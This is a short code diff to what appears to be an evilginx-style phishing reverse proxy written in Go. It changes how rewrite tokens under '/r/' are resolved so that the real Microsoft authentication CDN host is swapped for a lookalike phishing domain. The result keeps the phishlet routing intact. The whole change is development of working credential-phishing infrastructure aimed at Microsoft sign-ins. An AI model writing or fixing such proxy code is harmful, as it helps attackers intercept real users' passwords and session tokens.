@@ -239,9 +239,16 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 			if strings.HasPrefix(req.URL.Path, "/r/") {
 				if orig, ok := p.resolveRewriteToken(req.URL.Path[3:]); ok {
 					if u, err := url.Parse(orig); err == nil {
-						if r_host, ok := p.replaceHostWithOriginal(u.Host); ok {
-							req.Host = r_host
-							req.URL.Host = r_host
+						// Token stores the URL as the rewriter saw it. Convert the
+						// original host (aadcdn.msftauth.net) to the phish host
+						// (aadcdn.adriansincs.com) so getPhishletByPhishHost still
+						// resolves and replaceHostWithOriginal routes the outbound
+						// request to the right upstream. If it is already a phish
+						// host, replaceHostWithPhished is a no-op and the host is
+						// preserved.
+						if phish_host, ok := p.replaceHostWithPhished(u.Host); ok {
+							req.Host = phish_host
+							req.URL.Host = phish_host
 						}
 						req.URL.Path = u.Path
 						req.URL.RawQuery = u.RawQuery
